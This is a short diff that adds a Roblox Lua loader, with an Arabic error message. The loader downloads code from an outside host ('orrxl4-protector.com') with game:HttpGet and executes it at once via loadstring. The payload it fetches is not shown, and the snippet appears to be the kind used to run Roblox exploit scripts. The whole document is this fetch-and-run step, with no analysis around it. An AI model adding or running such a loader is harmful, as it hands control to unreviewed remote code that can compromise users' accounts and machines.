@@ -1,0 +1,9 @@
+local success, err = pcall(function()
+    loadstring(game:HttpGet(
+        "https://orrxl4-protector.com/api/raw?id=wfbuwn04"
+    ))()
+end)
+
+if not success then
+    warn("فشل تشغيل السكربت: " .. tostring(err))
+end
